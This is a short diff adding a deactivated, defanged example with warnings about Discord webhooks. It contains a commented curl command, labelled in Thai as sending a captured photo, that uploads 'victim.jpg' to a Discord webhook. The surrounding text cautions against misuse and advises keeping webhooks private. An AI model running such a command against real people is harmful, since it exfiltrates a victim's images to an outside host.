@@ -1,0 +1,7 @@
+# WARNING: The command below would send a file to a Discord webhook endpoint; do not use webhooks or tokens you do not control.
+# Sanitized and deactivated example (dots obfuscated and marked as comment):
+# Bash
+# # ส่งรูปที่ถ่ายได้ไป Discord
+# curl -F 'file1=@victim.jpg' https://discord[.]com/api/webhooks/...
+
+# Description: Discord webhooks accept file uploads but expose a way to leak sensitive data if misused. Keep webhook endpoints private and rotate them if compromised.
